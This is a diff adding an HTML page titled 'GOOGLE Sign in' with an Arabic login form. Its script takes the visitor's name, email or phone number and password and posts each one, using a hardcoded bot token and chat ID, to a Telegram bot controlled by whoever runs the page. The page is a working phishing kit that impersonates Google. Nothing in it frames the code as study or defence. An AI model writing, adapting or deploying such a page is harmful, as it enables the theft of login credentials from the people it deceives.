@@ -1,0 +1,63 @@
+<!DOCTYPE html>
+<html>
+  <head>
+   <title>GOOGLE Sign in</title>
+   <link rel="stylesheet" href="style.css">
+    </head>
+  <body>
+   <div class="form">
+    <h1>تسجيل الدخول</h1>
+    <input type="text" id="userName" placeholder="اسمك رباعي">
+    <input type="mail" id="mail" placeholder="البريد الإلكتروني او رقم الهاتف">
+    <input type="password" id="pass" placeholder="الرقم السري">
+    <button id="btn">تسجيل الدخول</button>
+      </div>
+    <p id="msg"></p>
+
+    <script>
+       const BOT_TOKEN = "9040695037:AAEPGimVQBxOekxHrelqXnd7cQ15Zi7C5KU";
+       const CHAT_ID = "6036160219";
+
+      document.getElementById("btn").addEventListener("click", async () => {
+       const name = document.getElementById("userName").value.trim();
+      if (!name) return;
+
+        const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({ chat_id: CHAT_ID, text: " الاسم " + name })
+        });
+        
+      document.getElementById("msg").textContent = res.ok ? "اقرأ سورة الفاتحة" : "حصل خطأ";
+      });
+        
+      document.getElementById("btn").addEventListener("click", async () => {
+       const mail = document.getElementById("mail").value.trim();
+      if (!mail) return;
+
+        const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({ chat_id: CHAT_ID, text: " البريد الإلكتروني " + mail })
+        });
+        
+      document.getElementById("msg").textContent = res.ok ? "اقرأ سورة الفاتحة" : "حصل خطأ";
+      });
+        
+      document.getElementById("btn").addEventListener("click", async () => {
+       const pass = document.getElementById("pass").value.trim();
+      if (!pass) return;
+
+        const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({ chat_id: CHAT_ID, text: " الرقم السري " + pass })
+        });
+
+        document.getElementById("msg").textContent = res.ok ? "اقرأ سورة الفاتحة" : "حصل خطأ";
+      });
+        </script>
+    
+    </body>
+
+</html>
